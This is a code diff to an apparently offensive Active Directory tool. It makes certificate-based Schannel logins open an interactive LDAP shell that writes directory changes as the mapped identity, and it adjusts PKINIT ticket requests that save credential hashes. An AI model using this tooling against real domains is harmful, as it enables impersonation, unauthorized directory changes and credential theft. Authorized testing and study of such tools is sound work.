@@ -1,8 +1,11 @@
 from __future__ import annotations
 
 from collections.abc import Callable
+from dataclasses import replace
 from pathlib import Path
 
+from ce2t.application.dc_resolution import resolve_domain_controller
+from ce2t.application.ldap_shell import LdapShell
 from ce2t.application.options import boolean_option
 from ce2t.application.outputs import create_private
 from ce2t.codecs.certificate import describe, load_pfx, load_pfx_der
@@ -20,9 +23,11 @@ class CertAuthService:
         self,
         authenticator: SchannelAuthenticator | None = None,
         pkinit: PkinitAuthenticator | None = None,
+        shell_reader: Callable[[str], str] = input,
     ) -> None:
         self._authenticator = authenticator or SchannelAuthenticator()
         self._pkinit = pkinit or PkinitAuthenticator()
+        self._shell_reader = shell_reader
 
     def run(self, context: ModuleRunContext) -> ModuleResult:
         method = context.values.get("METHOD", SCHANNEL).strip().casefold() or SCHANNEL
@@ -38,18 +43,22 @@ class CertAuthService:
         self, context: ModuleRunContext, settings: ConnectionSettings
     ) -> ModuleResult:
         certificate_pem, key_pem = _load(context, load_pfx)
+        settings = _resolve_settings(context, settings, use_ldaps=True)
         context.progress(f"Binding to {settings.dc_ip} with the certificate")
-        result = self._authenticator.authenticate(settings, certificate_pem, key_pem)
-        if not result.authenticated:
-            return ModuleResult(
-                status="error", messages=tuple(f"[WARNING]: {item}" for item in result.errors)
+        with self._authenticator.session(settings, certificate_pem, key_pem) as session:
+            if not session.authenticated or session.connection is None:
+                return ModuleResult(
+                    status="error",
+                    messages=tuple(f"[WARNING]: {item}" for item in session.errors),
+                )
+            context.progress(
+                f"The domain controller mapped the certificate to {session.identity}."
             )
+            shell = LdapShell(session.connection, session.base_dn, session.identity)
+            written = shell.run(self._shell_reader, context.progress)
         return ModuleResult(
             status="ok",
-            messages=(
-                f"The domain controller mapped the certificate to {result.identity}.",
-                "Authentication only; no credential material was recovered from the ticket.",
-            ),
+            messages=(f"LDAP shell as {session.identity} closed; {written} change(s) written.",),
         )
 
     def _pkinit_run(
@@ -71,6 +80,7 @@ class CertAuthService:
         try:
             if hash_path is not None:
                 hash_handle = create_private(hash_path, "CREDENTIAL_OUTPUT")
+            settings = _resolve_settings(context, settings, use_ldaps=False)
             context.progress(f"Requesting a ticket for {username} by PKINIT")
             result = self._pkinit.authenticate(
                 settings,
@@ -120,6 +130,17 @@ class CertAuthService:
                         ccache_path.unlink(missing_ok=True)
                     if hash_handle is not None and hash_path is not None and not hash_written:
                         hash_path.unlink(missing_ok=True)
+
+
+def _resolve_settings(
+    context: ModuleRunContext, settings: ConnectionSettings, *, use_ldaps: bool,
+) -> ConnectionSettings:
+    # Schannel always uses LDAPS; PKINIT needs a KDC address/realm, not an LDAP session.
+    resolved, notes = resolve_domain_controller(replace(settings, use_ldaps=use_ldaps))
+    resolved.validate()
+    for note in notes:
+        context.progress(note)
+    return resolved
 
 
 def _load(
